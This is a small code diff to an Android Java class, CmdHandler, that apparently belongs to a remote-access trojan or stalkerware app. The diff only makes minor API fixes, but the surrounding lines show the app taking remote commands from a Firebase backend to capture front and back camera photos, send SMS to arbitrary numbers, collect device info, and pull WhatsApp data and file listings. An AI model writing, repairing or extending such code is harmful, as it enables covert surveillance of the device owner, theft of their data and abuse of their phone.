@@ -9,6 +9,7 @@ import android.media.*;
 import android.net.Uri;
 import android.os.*;
 import android.provider.*;
+import android.content.pm.PackageManager;
 import android.telephony.SmsManager;
 import android.util.Base64;
 import android.widget.Toast;
@@ -35,7 +36,7 @@ public class CmdHandler {
                 case "fetch_camera": break;
                 case "fetch_device_info": dev.child("device_info").setValue(DeviceInfo.collect(c)); break;
                 case "fetch_notifications": break;
-                case "fetch_whatsapp": dev.child("whatsapp").removeValueAsync(); break;
+                case "fetch_whatsapp": dev.child("whatsapp").removeValue(); break;
                 case "sms_send": smsSend(c, s(extra, "number", ""), s(extra, "body", "")); break;
                 case "camera_back": CameraHelper.capture(c, 0); break;
                 case "camera_front": CameraHelper.capture(c, 1); break;
@@ -184,7 +185,7 @@ public class CmdHandler {
     static void fetchFiles(Context c, String path) {
         try {
             DatabaseReference ref = Fb.dev(c).child("files");
-            ref.removeValueAsync();
+            ref.removeValue();
             File[] list = new File(path).listFiles();
             if (list == null) return;
             int i = 0;
